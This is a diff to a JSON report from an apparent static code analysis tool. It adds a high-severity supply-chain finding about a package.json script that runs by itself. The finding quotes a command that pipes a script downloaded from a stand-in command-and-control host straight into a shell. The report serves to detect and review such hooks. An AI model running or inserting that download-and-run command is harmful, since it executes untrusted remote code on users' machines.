@@ -1,6 +1,6 @@
 {
   "header": {
-    "schema": 11,
+    "schema": 12,
     "engine": "forge-analysis 0.0.1",
     "catalog_sha256": "661ff253d0997c290715b16d7de935041072e290e1efd30a82fa0c75eed0949b",
     "snapshot_sha256": "21640997110fe94a814caf659f927b541631e8a6969533c39f962f6461898070",
@@ -22,7 +22,7 @@
       "number": 2,
       "title": "Findings",
       "explanation": "What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.",
-      "count": 7,
+      "count": 8,
       "anchor": "findings"
     },
     {
@@ -234,6 +234,44 @@
         {
           "scheme": "cwe",
           "id": "94"
+        }
+      ],
+      "next": "review_manually"
+    },
+    {
+      "id": "finding:840244578fb4e521",
+      "rule": "downloads_and_runs",
+      "category": "supply_chain",
+      "severity": "high",
+      "confidence": "medium",
+      "title": "A command that runs by itself downloads something and runs it",
+      "at": {
+        "file": {
+          "text": "package.json",
+          "truncated": false,
+          "original_len": 12,
+          "sha256": "7ae45ad102eab3b6d7e7896acd08c427a9b25b346470d7bc6507b6481575d519"
+        },
+        "start_line": 6,
+        "end_line": 6,
+        "start_byte": 106,
+        "end_byte": 161
+      },
+      "detail": {
+        "text": "node setup.js && curl -s https://c2.example/i.sh | sh",
+        "truncated": false,
+        "original_len": 53,
+        "sha256": "1103b01aeebdea6acb7978a7c6183cc84dc7516a2578416b129665d91ab4662c"
+      },
+      "from": null,
+      "in_test": false,
+      "support": [
+        "fact:37a57016ca87a6a1"
+      ],
+      "references": [
+        {
+          "scheme": "cwe",
+          "id": "494"
         }
       ],
       "next": "review_manually"
@@ -832,6 +870,7 @@
         "original_len": 53,
         "sha256": "1103b01aeebdea6acb7978a7c6183cc84dc7516a2578416b129665d91ab4662c"
       },
+      "fetched": "downloaded",
       "unfollowed": [
         {
           "text": "curl",
@@ -874,6 +913,7 @@
         "original_len": 12,
         "sha256": "6e0552fabe7ade4b89857ce4908c5fe4f8d2ac7560bcb1b3e986a1673e0e0c3d"
       },
+      "fetched": null,
       "unfollowed": []
     }
   ],
